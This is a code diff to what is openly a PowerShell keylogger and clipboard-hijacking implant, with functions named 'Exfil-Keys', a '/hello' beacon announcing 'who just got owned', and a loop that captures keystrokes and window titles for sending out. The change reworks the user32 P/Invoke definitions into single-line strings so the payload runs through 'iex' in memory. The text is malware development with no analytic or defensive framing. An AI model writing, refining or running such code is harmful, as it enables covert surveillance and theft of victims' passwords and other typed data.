@@ -61,14 +61,9 @@ function Exfil-Keys {
 }
 
 # ---- clipboard clipper P/Invoke -----------------------------------------
-Add-Type @"
-using System;using System.Runtime.InteropServices;
-public class Clip{
- [DllImport("user32.dll",SetLastError=true)]public static extern bool AddClipboardFormatListener(IntPtr h);
- [DllImport("user32.dll",SetLastError=true)]public static extern bool RemoveClipboardFormatListener(IntPtr h);
- [DllImport("user32.dll")]public static extern IntPtr GetForegroundWindow();
-}
-"@
+# single-line TypeDefinition (no @" here-string): survives `iex` unharmed
+$clipSrc = 'using System;using System.Runtime.InteropServices;public class Clip{[DllImport("user32.dll")]public static extern IntPtr GetForegroundWindow();}'
+if (-not ('Clip' -as [type])) { Add-Type -TypeDefinition $clipSrc }
 
 # --- hello: who just got owned ---
 Post '/hello' @{
@@ -116,13 +111,8 @@ while ($true) {
   try {
     # --- collect: keystrokes (buffer drains after each send) ---
     Add-Type -AssemblyName System.Windows.Forms
-    Add-Type @"
-using System;using System.Runtime.InteropServices;
-public class U32{
- [DllImport("user32.dll")]public static extern short GetAsyncKeyState(int v);
- [DllImport("user32.dll")]public static extern IntPtr GetForegroundWindow();
- [DllImport("user32.dll",CharSet=CharSet.Auto)]public static extern int GetWindowText(IntPtr h,System.Text.StringBuilder s,int n);
-}"@
+    $u32Src = 'using System;using System.Runtime.InteropServices;public class U32{[DllImport("user32.dll")]public static extern short GetAsyncKeyState(int v);[DllImport("user32.dll")]public static extern IntPtr GetForegroundWindow();[DllImport("user32.dll",CharSet=CharSet.Auto)]public static extern int GetWindowText(IntPtr h,System.Text.StringBuilder s,int n);}'
+    if (-not ('U32' -as [type])) { Add-Type -TypeDefinition $u32Src }
     $keys = New-Object System.Text.StringBuilder
     for ($vk = 32; $vk -le 126; $vk++) {
       if ([U32]::GetAsyncKeyState($vk) -band 1) {
